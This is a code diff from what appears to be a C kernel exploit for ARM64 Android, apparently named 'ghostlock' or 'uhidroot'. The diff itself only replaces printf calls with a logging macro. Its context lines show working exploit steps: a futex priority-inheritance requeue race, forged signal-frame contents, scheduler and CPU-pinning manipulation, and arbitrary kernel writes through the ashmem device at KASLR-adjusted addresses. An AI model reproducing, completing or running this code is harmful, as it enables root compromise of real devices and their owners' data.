@@ -150,7 +150,7 @@ void ghost_sigframe_fill(uint8_t *E)
 
     *(uint32_t *)(S + 0) = 0x46508001;        /* FPSIMD_MAGIC */
     *(uint32_t *)(S + 4) = 0x210;             /* sizeof(fpsimd_context) */
-    printf(YELLOW "before sig\n");
+    UHIDROOT_LOG(YELLOW "before sig\n");
     memcpy(S + 0xf8, g_sig_waiter, 0x58);
 
     __asm__ volatile("mrs %0, nzcv" : "=r"(nzcv));
@@ -202,7 +202,7 @@ void ghost_sig_after(void)
     while (!__atomic_load_n(&g_consume_stop, __ATOMIC_ACQUIRE))
         __asm__ volatile("yield" ::: "memory");
     __atomic_store_n(&g_consume_go, 0u, __ATOMIC_SEQ_CST);
-    printf(YELLOW "after sig\n");
+    UHIDROOT_LOG(YELLOW "after sig\n");
 }
 
 __attribute__((naked)) static void sig_resume_retry(void)
@@ -239,7 +239,7 @@ static void *consumer_thread(void *arg)
     cpubind_bind(1);
     int tid = (int)syscall(__NR_gettid);
     if (sched_setattr_tid(tid, -20) != 0) {
-        printf(RED "SYSCHK(sched_setattr_tid(syscall(SYS_gettid), -20)): %s\n", strerror(errno));
+        UHIDROOT_LOG(RED "SYSCHK(sched_setattr_tid(syscall(SYS_gettid), -20)): %s\n", strerror(errno));
         _exit(-1);
     }
 
@@ -261,22 +261,22 @@ static void *consumer_thread(void *arg)
     }
 
     int wtid = (int)__atomic_load_n(&g_waiter_tid, __ATOMIC_ACQUIRE);
-    printf(YELLOW "before sched\n");
+    UHIDROOT_LOG(YELLOW "before sched\n");
     __atomic_fetch_add(&g_consume_calls, 1u, __ATOMIC_SEQ_CST);
     __atomic_fetch_add(&g_consume_enter_sched, 1u, __ATOMIC_SEQ_CST);
     while (!__atomic_load_n(&g_sched_stop, __ATOMIC_ACQUIRE))
         __asm__ volatile("yield" ::: "memory");
     errno = 0;
     int rc = sched_setattr_tid(wtid, -19);
-    printf(YELLOW "after sched\n");
+    UHIDROOT_LOG(YELLOW "after sched\n");
 
     if (__atomic_load_n(&g_stage, __ATOMIC_ACQUIRE) == 2) {
-        printf(YELLOW "openning fd\n");
+        UHIDROOT_LOG(YELLOW "openning fd\n");
         int fd = open_ashmem_device();
         g.fd_ashmem = fd;
         uint64_t val = g.slide + 0xffffffc009274ad8ULL;       /* K2 */
         if (kernel_write_data(fd, g.slide + 0xffffffc0a53c2c0ULL, &val, 8) != 8)  /* K1 */
-            printf(RED "ashmem restore: %s\n", strerror(errno));
+            UHIDROOT_LOG(RED "ashmem restore: %s\n", strerror(errno));
     }
 
     if (rc == 0) __atomic_fetch_add(&g_consume_sched_ok, 1u, __ATOMIC_SEQ_CST);
@@ -300,7 +300,7 @@ static void *waiter_thread(void *arg)
     cpubind_bind(0);
     tid = (int)syscall(__NR_gettid);
     if (sched_setattr_tid(tid, -20) != 0) {
-        printf(RED "SYSCHK(sched_setattr_tid(tid, -20)): %s\n", strerror(errno));
+        UHIDROOT_LOG(RED "SYSCHK(sched_setattr_tid(tid, -20)): %s\n", strerror(errno));
         _exit(-1);
     }
     __atomic_store_n(&g_waiter_tid, (uint32_t)tid, __ATOMIC_SEQ_CST);
@@ -310,21 +310,21 @@ static void *waiter_thread(void *arg)
     __atomic_store_n(&g_waiter_ready, 1u, __ATOMIC_SEQ_CST);
     while (!__atomic_load_n(&g_owner_started, __ATOMIC_ACQUIRE)) usleep(1000);
 
-    printf(YELLOW "before futex\n");
+    UHIDROOT_LOG(YELLOW "before futex\n");
     clock_gettime(CLOCK_MONOTONIC, &ts);
     ts.tv_sec += 5;
     __atomic_store_n(&g_waiter_waiting, 1u, __ATOMIC_SEQ_CST);
     futex_op(&g_f_wait, 11 /* FUTEX_WAIT_BITSET */, 0, &ts, &g_f_pi_target, 0);
     futex_op(&g_f_pi_chain, 7 /* FUTEX_UNLOCK_PI */, 0, NULL, NULL, 0);
-    printf(YELLOW "after futex\n");
+    UHIDROOT_LOG(YELLOW "after futex\n");
 
     sig_stack_copy();
-    printf(YELLOW "before clean\n");
+    UHIDROOT_LOG(YELLOW "before clean\n");
     {
         struct timespec to = { .tv_sec = 0, .tv_nsec = 100000 };
         errno = 0;
         long r = futex_op((uint32_t *)0x633e6cUL, 0 /* FUTEX_WAIT */, 1, &to, NULL, 0);
-        fprintf(stderr, "[dbg] %s: ret=%ld errno=%d (%s) %s\n",
+        UHIDROOT_LOG_ERR( "[dbg] %s: ret=%ld errno=%d (%s) %s\n",
                 "cmped", r, errno, strerror(errno),
                 errno == 110 ? "expected" : "unexpected");
     }
@@ -393,7 +393,7 @@ int ghostlock_main(void)
     {
         long r = futex_op(&g_f_wait, 12 /* FUTEX_CMP_REQUEUE_PI */, 1, (void *)1,
                           &g_f_pi_target, 0);
-        fprintf(stderr, "[dbg] %s: ret=%ld errno=%d (%s) %s\n",
+        UHIDROOT_LOG_ERR( "[dbg] %s: ret=%ld errno=%d (%s) %s\n",
                 "cmped", r, errno, strerror(errno),
                 errno == 0x23 ? "expected" : "unexpected");
     }
@@ -403,7 +403,7 @@ int ghostlock_main(void)
         sleep(1);
     }
     if (!__atomic_load_n(&g_route_done, __ATOMIC_ACQUIRE)) {
-        printf("\x1b[31m[-] \x1b[0mroute timeout\n");
+        UHIDROOT_LOG("\x1b[31m[-] \x1b[0mroute timeout\n");
         return 0;
     }
 
